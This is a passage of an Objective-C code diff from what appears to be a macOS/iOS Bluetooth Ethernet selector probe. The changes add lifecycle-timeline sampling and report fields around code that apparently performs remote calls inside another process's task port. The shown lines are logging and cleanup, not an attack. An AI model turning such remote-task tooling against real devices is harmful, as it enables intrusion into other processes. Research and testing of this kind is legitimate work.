+    postInterfaceSample[@"ifnetIdentityExact"] = @(
+        lifecycleIfnetIdentityExact);
+    lifecyclePostInterfaceExact =
+        [postInterfaceSample[@"chainExact"] boolValue] &&
+        lifecycleIfnetIdentityExact;
+    [lifecycleTimeline addObject:[postInterfaceSample copy]];
+    report[@"lifecyclePostInterfaceExact"] = @(
+        lifecyclePostInterfaceExact);
+    failureStage = @"lifecycle-post-interface";
+    if (!lifecyclePostInterfaceExact) goto cleanup;
 
     BOOL stockCallbackConsumed =
         CNDPhysicalBluetoothSelectorConsumeStockCallback(
             remoteScratch, controllerCookie, createdBSDName, nonce,
-            callerPID, report);
+            callerPID, targetTask, remoteConnection,
+            observedInterfaceObject, lifecycleTimeline, report);
     failureStage = @"stock-callback-consumption";
     if (!stockCallbackConsumed) goto cleanup;
     failureStage = @"cleanup";
 
 cleanup: {
+        if (targetTask != 0 && MACH_PORT_VALID(remoteConnection)) {
+            [lifecycleTimeline addObject:
+                CNDPhysicalBluetoothSelectorCaptureLifecycleSample(
+                    @"pre-connection-close", targetTask,
+                    remoteConnection, observedInterfaceObject)];
+        }
+        NSDictionary<NSString *, id> *lifecycleSummary =
+            CNDPhysicalBluetoothSelectorSummarizeLifecycleTimeline(
+                lifecycleTimeline);
+        report[@"lifecycleTimeline"] = lifecycleTimeline;
+        report[@"lifecycleTimelineSummary"] = lifecycleSummary;
+        report[@"lifecycleTimelinePhysicalRunCompleted"] = @(
+            lifecycleTimeline.count > 0);
+        report[@"lifecycleTimelineClaimedTransition"] =
+            lifecycleSummary[@"transitionObserved"] ?: @NO;
+        report[@"lifecycleTimelineTransitionCause"] =
+            lifecycleSummary[@"transitionCause"] ?:
+                @"no-transition-observed";
+
         kern_return_t connectionServiceRelease =
             MACH_PORT_VALID(targetConnectionService)
             ? (sessionInitialized && remote_call_current_success()
@@ -2682,7 +3190,7 @@ void CNDPhysicalBluetoothIOUserEthernetSelectorProbeRun(
             &gCNDPhysicalBluetoothSelectorProbeRunning, 0, 1)) {
         NSDictionary *report = @{
             @"schema": @CND_BT_SELECTOR_SCHEMA,
-            @"schemaVersion": @7,
+            @"schemaVersion": @8,
             @"evidenceClass": @"not-run",
             @"result": @"refused-already-running",
         };
